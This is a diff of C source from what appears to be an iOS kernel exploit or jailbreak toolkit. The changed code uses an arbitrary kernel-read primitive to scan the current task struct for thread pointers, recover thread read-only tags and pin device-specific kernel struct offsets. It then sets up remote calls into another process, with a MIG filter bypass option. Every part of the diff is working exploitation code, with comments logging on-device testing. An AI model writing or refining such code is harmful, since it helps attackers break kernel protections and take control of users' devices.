@@ -4926,19 +4926,19 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
     samples[0].hdr = samples[1].hdr = krw_thread_zone_hdr;
     samples[0].epp = samples[1].epp = krw_thread_zone_epp;
 
-    // Scan task struct for the threads queue_head over upstream
-    // Terminus-derived candidates (kolbicz Beta 5 core /
-    // Revealer-team Terminus rc_layout + offsets_24a94425.h):
-    //   tt_next = t_tro - 0x10 (queue_chain precedes t_tro)
-    //   24A446H18_5 (this device): t_tro 0x420 -> tt 0x410
-    //   24A446H18 (18,1/18,2/18,3): t_tro 0x428 -> tt 0x418
-    //   24B156A13:                  t_tro 0x408 -> tt 0x3f8
-    // The earlier xnu-main header-tally candidates (0x380..0x3d0,
-    // +808-shifted variants) were dropped: published xnu main is
-    // xnu-12377-era and xnu-13432 sources are unpublished, so
-    // those tallies never described this kernel (they also never
-    // contained the correct 0x410 here). Alignment uses VA
-    // pageoff (== PA pageoff), no walk needed for filtering.
+    // Scan the task struct for the thread BASE pointer stored at
+    // the threads queue head over upstream Terminus-derived
+    // candidates (kolbicz Beta 5 core / Revealer-team Terminus
+    // rc_layout + offsets_24a94425.h). RCTaskThreadsOffset=0x50
+    // is constant across supported families, and the stored value
+    // is the thread base (not a &thread->queue_chain link):
+    // upstream validation reads thread fields at base+chain and
+    // compares tro owner against that same value. Device proof
+    // 11:37 (#143): task+0x50 canon pageoff 0x100 = threads-zone
+    // element idx0 under hdr256/elem2016 exactly, while the old
+    // link-form (-tt) scan wrapped it to idx7 rem 0x4d0 and hit
+    // only a spurious equal-pair at 0x358. Alignment uses the PA
+    // pageoff (== VA pageoff), no walk needed for filtering.
     // Pure reads of the task page; no deref.
     uint64_t selfTask = task_self();
     uint32_t chosenOff = 0;
@@ -4954,8 +4954,6 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
     uint32_t hitIP[8] = {0, 0, 0, 0, 0, 0, 0, 0};
     int hitCnt = 0;
     if (selfTask && krw_thread_zone_elemsize && krw_thread_zone_epp) {
-        static const uint32_t ttCands[5] = {
-            0x410, 0x418, 0x408, 0x400, 0x3f8 };
         uint64_t vals[121];
         for (int i = 0; i < 121; i++)
             vals[i] = kread64(selfTask + 0x40 + i * 8);
@@ -4971,48 +4969,44 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
                    (unsigned long long)dv2, (unsigned long long)selfTask);
             fflush(stdout);
         }
-        for (int ti = 0; ti < 5; ti++) {
-            uint32_t tt = ttCands[ti];
-            for (int oi = 0; oi < 120; oi++) {
-                uint32_t off = 0x40 + (uint32_t)oi * 8;
-                uint64_t vN = vals[oi], vP = vals[oi + 1];
-                uint64_t eN = vN ? rc_canonical_from_raw44(vN) : 0;
-                uint64_t candN = (eN > tt) ? eN - tt : 0;
-                if (!candN) continue;
-                uint64_t poN = candN & 0x3fffULL;
-                // Solve hdr from residue instead of trusting the
-                // zoneprobe hdr field (#142): element bases satisfy
-                // po = hdr + idx*elem, so hdr == po % elem for every
-                // genuine candidate. Device 11:27: probe hdr=256 left
-                // zero candidates while cfgDiag showed a genuine
-                // thread at rem 0x3d0 -- hdr field or geometry differs.
-                uint32_t resN = (uint32_t)(poN % krw_thread_zone_elemsize);
-                uint32_t idxN = (uint32_t)(poN / krw_thread_zone_elemsize);
-                if (idxN >= krw_thread_zone_epp) continue;
-                if (nearCnt < 4) { nearOff[nearCnt] = off; nearIdx[nearCnt] = idxN; }
-                nearCnt++;
-                uint64_t eP = vP ? rc_canonical_from_raw44(vP) : 0;
-                uint64_t candP = (eP > tt) ? eP - tt : 0;
-                if (!candP) continue;
-                uint64_t poP = candP & 0x3fffULL;
-                if ((poP % krw_thread_zone_elemsize) != resN) continue;
-                uint32_t idxP = (uint32_t)(poP / krw_thread_zone_elemsize);
-                if (idxP >= krw_thread_zone_epp) continue;
-                headCands++;
-                if (hitCnt < 8) {
-                    hitOff[hitCnt] = off; hitTT[hitCnt] = tt;
-                    hitIN[hitCnt] = idxN; hitIP[hitCnt] = idxP;
-                }
-                hitCnt++;
-                if (headCands == 1) {
-                    chosenOff = off; chosenTT = tt; chosenHdr = resN;
-                    samples[0].hdr = samples[1].hdr = resN;
-                    samples[0].raw = vN; samples[0].elemCanon = candN;
-                    samples[1].raw = vP; samples[1].elemCanon = candP;
-                }
+        // Base-form scan (#143): prefer upstream-constant 0x50,
+        // else require a unique PA-element-aligned hit. The
+        // pre-#143 link-form pair scan (subtract tt, pair residue
+        // agreement) could never match the true base-form offset;
+        // its only hits were an equal-value pair at 0x358 counted
+        // once per tt candidate (headCands=5, samples zeroed).
+        uint32_t baseOff[16];
+        uint64_t baseRaw[16];
+        uint64_t baseElem[16];
+        int baseCnt = 0;
+        for (int oi = 0; oi < 121; oi++) {
+            uint64_t v = vals[oi];
+            if (!v) continue;
+            uint64_t cand = rc_canonical_from_raw44(v);
+            uint64_t pa = 0;
+            if (!cand || !rc_threads_elem_aligned(cand, &pa)) continue;
+            uint32_t off = 0x40 + (uint32_t)oi * 8;
+            uint32_t idx = (uint32_t)(((pa & 0x3fffULL) - krw_thread_zone_hdr) /
+                                      krw_thread_zone_elemsize);
+            if (nearCnt < 4) { nearOff[nearCnt] = off; nearIdx[nearCnt] = idx; }
+            nearCnt++;
+            if (baseCnt < 16) {
+                baseOff[baseCnt] = off; baseRaw[baseCnt] = v;
+                baseElem[baseCnt] = cand;
             }
+            baseCnt++;
+            if (hitCnt < 8) {
+                hitOff[hitCnt] = off; hitTT[hitCnt] = 0;
+                hitIN[hitCnt] = idx; hitIP[hitCnt] = idx;
+            }
+            hitCnt++;
         }
-        if (headCands != 1) {
+        headCands = baseCnt;
+        int chosenIdx = -1;
+        for (int bi = 0; bi < baseCnt && bi < 16; bi++)
+            if (baseOff[bi] == 0x50) chosenIdx = bi;
+        if (chosenIdx < 0 && baseCnt == 1) chosenIdx = 0;
+        if (chosenIdx < 0) {
             chosenOff = 0;
             memset(samples, 0, sizeof(samples));
             samples[0].label = "thr-head";
@@ -5022,13 +5016,24 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
             samples[0].hdr = samples[1].hdr = krw_thread_zone_hdr;
             samples[0].epp = samples[1].epp = krw_thread_zone_epp;
         } else {
-            // Pin runtime offsets (single source for all walks).
-            // t_tro immediately follows the queue_chain (tt_next),
-            // so pin it too (rc_layout derives it the same way).
+            chosenOff = baseOff[chosenIdx];
+            chosenHdr = krw_thread_zone_hdr;
+            samples[0].raw = baseRaw[chosenIdx];
+            samples[0].elemCanon = baseElem[chosenIdx];
+            samples[0].hdr = krw_thread_zone_hdr;
+            for (int bi = 0; bi < baseCnt && bi < 16; bi++) {
+                if (baseElem[bi] == samples[0].elemCanon) continue;
+                samples[1].raw = baseRaw[bi];
+                samples[1].elemCanon = baseElem[bi];
+                samples[1].hdr = krw_thread_zone_hdr;
+                break;
+            }
+            // Pin only the task offset. tt_next/t_tro are not
+            // derivable from a base pointer; the dummy-thread
+            // discriminator owns tt once tro deref works. Zone
+            // hdr stays the zoneprobe value (#142 residue pinning
+            // removed: alignment above already validates it).
             off_task_threads_next = chosenOff;
-            off_thread_task_threads_next = chosenTT;
-            krw_thread_zone_hdr = chosenHdr;
-            off_thread_t_tro = chosenTT + 0x10;
         }
     }
     printf("[td] d1b headOff=%x cands=%d tt=%x hdr=%x\n", chosenOff, headCands, chosenTT, chosenHdr);
@@ -5129,7 +5134,7 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
     {
         uint64_t cfgRaw = selfTask ? kread64(selfTask + off_task_threads_next) : 0;
         uint64_t cfgCanon = cfgRaw ? rc_canonical_from_raw44(cfgRaw) : 0;
-        uint64_t cfgCand = (cfgCanon > off_thread_task_threads_next) ? cfgCanon - off_thread_task_threads_next : 0;
+        uint64_t cfgCand = cfgCanon;  // base-form (#143): no tt subtraction
         uint64_t cfgPA = 0, cfgPo = 0, cfgRem = 0;
         if (cfgCand && rc_pa_for_canon(cfgCand, &cfgPA)) {
             cfgPo = cfgPA & 0x3fffULL;
@@ -6184,6 +6189,15 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     // discriminator: a wrong configured offset must reach the probe,
     // not bail here.
     uint64_t dummyTroRaw = kread64(dummyThreadAddr + off_thread_t_tro);
+    {
+        static int dummyTroLogs = 0;
+        if (dummyTroLogs++ < 4) {
+            printf("[td] dummyTroRaw=%llx dummyThread=%llx\n",
+                   (unsigned long long)dummyTroRaw,
+                   (unsigned long long)dummyThreadAddr);
+            fflush(stdout);
+        }
+    }
     rc_learn_tro_tag(rc_canonical_from_raw44(dummyTroRaw));
     uint64_t dummyThreadTro = rc_tro_tagged_from_raw(dummyTroRaw);
     bool troOk = is_kaddr_valid(dummyThreadTro);
